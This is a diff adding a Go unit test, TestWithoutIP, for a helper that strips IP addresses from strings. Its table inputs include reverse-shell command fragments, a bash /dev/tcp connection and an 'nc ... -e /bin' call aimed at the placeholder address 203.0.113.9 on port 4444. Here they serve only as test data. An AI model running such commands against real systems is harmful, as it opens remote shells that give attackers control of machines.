@@ -269,3 +269,16 @@ func TestOldRulesTable(t *testing.T) {
 		s.Close()
 	}
 }
+
+func TestWithoutIP(t *testing.T) {
+	for in, want := range map[string]string{
+		"/dev/tcp/203.0.113.9/4444":   "/dev/tcp/",
+		"nc 203.0.113.9 4444 -e /bin": " 4444 -e /bin",
+		"203.0.113.9":                 "203.0.113.9",
+		"python3.11 -m http":          "python3.11 -m http",
+	} {
+		if got := withoutIP(in); got != want {
+			t.Errorf("%q : %q, attendu %q", in, got, want)
+		}
+	}
+}
